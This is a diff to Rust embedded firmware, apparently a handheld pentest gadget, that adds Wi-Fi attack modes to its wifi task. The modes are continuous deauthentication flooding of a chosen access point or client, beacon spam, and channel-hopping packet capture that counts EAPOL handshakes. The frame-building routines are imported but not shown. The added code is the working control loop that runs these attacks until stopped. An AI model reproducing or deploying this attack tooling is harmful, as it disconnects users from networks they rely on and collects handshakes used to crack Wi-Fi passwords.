@@ -4,14 +4,21 @@
 use crate::{
     hal::led::Rgb,
     modules::wifi::{
+        attacks::{run_beacon_spam, send_deauth_broadcast, send_deauth_targeted},
         dhcp::run_dhcp_server,
         net::{WIFI_NET_RESOURCES, WifiMode, WifiNetSession},
+        pcap,
         scan::{WIFI_ALL_CHANNELS, WIFI_PRIORITY_CHANNELS},
         sniffer::{WIFI_SNIFFER_QUEUE, WifiScanner},
         webui::{WEBUI_CHANNEL, WEBUI_SSID, run_webui_server},
     },
-    sys::bus::{APP_EVENTS, AppEvent, LED_COMMANDS, LedCommand, WIFI_COMMANDS, WifiCommand},
+    sys::bus::{
+        APP_EVENTS, AppEvent, LED_COMMANDS, LedCommand, WIFI_COMMANDS, WIFI_PCAP_ACTIVE_CHANNEL,
+        WIFI_PCAP_BEACON_COUNT, WIFI_PCAP_EAPOL_COUNT, WIFI_TX_BEACON_COUNT, WIFI_TX_DEAUTH_COUNT,
+        WifiCommand, reset_wifi_attack_counters,
+    },
 };
+use core::sync::atomic::Ordering;
 use embassy_futures::{
     join::{join, join3},
     select::{Either, select},
@@ -247,6 +254,187 @@ pub async fn wifi_task(
                     }
                     Err(e) => {
                         println!("[wifi] STA start error: {:?}", e);
+                    }
+                }
+            }
+            WifiCommand::StartDeauth {
+                ap,
+                client,
+                channel,
+            } => {
+                reset_wifi_attack_counters();
+                while WIFI_SNIFFER_QUEUE.try_receive().is_ok() {}
+                match WifiScanner::start(wifi_ctrl, wifi.reborrow()).await {
+                    Ok(scanner) => {
+                        _active_mode = WifiMode::Sniffer;
+                        let _ = LED_COMMANDS.try_send(LedCommand::SetOverride(Rgb {
+                            r: 220,
+                            g: 0,
+                            b: 0,
+                        }));
+                        let mut seq: u16 = 0;
+                        'deauth: loop {
+                            let burst = async {
+                                match client {
+                                    Some(target) => {
+                                        send_deauth_targeted(&target, &ap, channel, &mut seq).await
+                                    }
+                                    None => send_deauth_broadcast(&ap, channel, &mut seq).await,
+                                }
+                            };
+                            match select(burst, WIFI_COMMANDS.receive()).await {
+                                Either::First(Ok(sent)) => {
+                                    WIFI_TX_DEAUTH_COUNT.fetch_add(sent, Ordering::Relaxed);
+                                    embassy_time::Timer::after_millis(15).await;
+                                }
+                                Either::First(Err(e)) => {
+                                    println!("[wifi] deauth tx error: {:?}", e);
+                                    break 'deauth;
+                                }
+                                Either::Second(next) => {
+                                    match next {
+                                        WifiCommand::Stop | WifiCommand::StopScan => {}
+                                        other => pending_cmd = Some(other),
+                                    }
+                                    break 'deauth;
+                                }
+                            }
+                        }
+                        scanner.stop().await;
+                        reset_wifi_attack_counters();
+                        _active_mode = WifiMode::Idle;
+                        let _ = LED_COMMANDS.try_send(LedCommand::RestoreUser);
+                    }
+                    Err(e) => {
+                        println!("[wifi] deauth start error: {:?}", e);
+                    }
+                }
+            }
+            WifiCommand::StartBeaconSpam { mode } => {
+                reset_wifi_attack_counters();
+                while WIFI_SNIFFER_QUEUE.try_receive().is_ok() {}
+                match WifiScanner::start(wifi_ctrl, wifi.reborrow()).await {
+                    Ok(scanner) => {
+                        _active_mode = WifiMode::Sniffer;
+                        let _ = LED_COMMANDS.try_send(LedCommand::SetOverride(Rgb {
+                            r: 220,
+                            g: 120,
+                            b: 0,
+                        }));
+                        let mut seq: u16 = 0;
+                        let mut seed: u64 = net_seed | 1;
+                        'spam: loop {
+                            let burst = run_beacon_spam(mode, 1, &mut seed, &mut seq);
+                            match select(burst, WIFI_COMMANDS.receive()).await {
+                                Either::First(Ok(sent)) => {
+                                    WIFI_TX_BEACON_COUNT.fetch_add(sent, Ordering::Relaxed);
+                                }
+                                Either::First(Err(e)) => {
+                                    println!("[wifi] beacon spam tx error: {:?}", e);
+                                    break 'spam;
+                                }
+                                Either::Second(next) => {
+                                    match next {
+                                        WifiCommand::Stop | WifiCommand::StopScan => {}
+                                        other => pending_cmd = Some(other),
+                                    }
+                                    break 'spam;
+                                }
+                            }
+                        }
+                        scanner.stop().await;
+                        reset_wifi_attack_counters();
+                        _active_mode = WifiMode::Idle;
+                        let _ = LED_COMMANDS.try_send(LedCommand::RestoreUser);
+                    }
+                    Err(e) => {
+                        println!("[wifi] beacon spam start error: {:?}", e);
+                    }
+                }
+            }
+            WifiCommand::StartPcapCapture { mut hop_all } => {
+                reset_wifi_attack_counters();
+                while WIFI_SNIFFER_QUEUE.try_receive().is_ok() {}
+                let base = pcap::stats();
+                pcap::set_active(true);
+                match WifiScanner::start(wifi_ctrl, wifi.reborrow()).await {
+                    Ok(mut scanner) => {
+                        _active_mode = WifiMode::Sniffer;
+                        let _ = LED_COMMANDS.try_send(LedCommand::SetOverride(Rgb {
+                            r: 120,
+                            g: 0,
+                            b: 220,
+                        }));
+                        let mut ch_idx: usize = 0;
+                        'pcap: loop {
+                            let channels: &[u8] = if hop_all {
+                                &WIFI_ALL_CHANNELS
+                            } else {
+                                &WIFI_PRIORITY_CHANNELS
+                            };
+                            let ch = channels[ch_idx % channels.len()];
+                            ch_idx = ch_idx.wrapping_add(1);
+                            WIFI_PCAP_ACTIVE_CHANNEL.store(ch, Ordering::Relaxed);
+
+                            match select(scanner.dwell_channel(ch), WIFI_COMMANDS.receive()).await {
+                                Either::First(()) => {
+                                    while let Ok(ap) = WIFI_SNIFFER_QUEUE.try_receive() {
+                                        let _ = APP_EVENTS.try_send(AppEvent::WifiAp(ap));
+                                    }
+                                    let s = pcap::stats();
+                                    WIFI_PCAP_EAPOL_COUNT.store(
+                                        s.eapol.saturating_sub(base.eapol),
+                                        Ordering::Relaxed,
+                                    );
+                                    WIFI_PCAP_BEACON_COUNT.store(
+                                        s.beacons
+                                            .saturating_sub(base.beacons)
+                                            .saturating_add(
+                                                s.probe_responses
+                                                    .saturating_sub(base.probe_responses),
+                                            ),
+                                        Ordering::Relaxed,
+                                    );
+                                    while let Ok(next) = WIFI_COMMANDS.try_receive() {
+                                        match next {
+                                            WifiCommand::Stop | WifiCommand::StopScan => {
+                                                break 'pcap;
+                                            }
+                                            WifiCommand::SetHopMode(h)
+                                            | WifiCommand::StartPcapCapture { hop_all: h } => {
+                                                hop_all = h;
+                                                ch_idx = 0;
+                                            }
+                                            other => {
+                                                pending_cmd = Some(other);
+                                                break 'pcap;
+                                            }
+                                        }
+                                    }
+                                }
+                                Either::Second(next) => match next {
+                                    WifiCommand::Stop | WifiCommand::StopScan => break 'pcap,
+                                    WifiCommand::SetHopMode(h)
+                                    | WifiCommand::StartPcapCapture { hop_all: h } => {
+                                        hop_all = h;
+                                        ch_idx = 0;
+                                    }
+                                    other => {
+                                        pending_cmd = Some(other);
+                                        break 'pcap;
+                                    }
+                                },
+                            }
+                        }
+                        scanner.stop().await;
+                        pcap::set_active(false);
+                        reset_wifi_attack_counters();
+                        _active_mode = WifiMode::Idle;
+                        let _ = LED_COMMANDS.try_send(LedCommand::RestoreUser);
+                    }
+                    Err(e) => {
+                        pcap::set_active(false);
+                        println!("[wifi] pcap capture start error: {:?}", e);
                     }
                 }
             }
